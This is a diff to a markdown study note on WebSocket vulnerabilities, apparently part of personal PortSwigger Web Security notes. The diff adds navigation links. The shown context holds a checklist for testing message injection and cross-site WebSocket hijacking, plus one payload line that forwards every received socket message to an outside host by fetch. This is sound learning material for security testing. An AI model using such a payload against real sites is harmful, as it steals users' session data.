@@ -1,4 +1,5 @@
 # 🧦 WebSocket Vulnerabilities
+> 🏛️ [[🏛️ HOME]]  ·  [[PortSwigger_WebSecurity/README|Web Security]]
 
 > [!TLDR]
 > **WHEN:** The app uses WebSockets (`ws://`/`wss://`) and the usual web bugs apply to messages, or the handshake lacks origin/CSRF protection.
@@ -122,3 +123,7 @@ ws.onmessage=e=>fetch('https://oast.site/?d='+encodeURIComponent(e.data));
 > - [ ] Injected into every message field (XSS/SQLi) — reflected becomes stored
 > - [ ] Tested CSWSH (off-site socket with victim cookies)
 > - [ ] Checked Origin validation + CSRF token on handshake
+
+---
+> [!INFO] 🗂️ Navigation
+> 🏛️ Home → [[🏛️ HOME]]  ·  [[PortSwigger_WebSecurity/README|Web Security]]
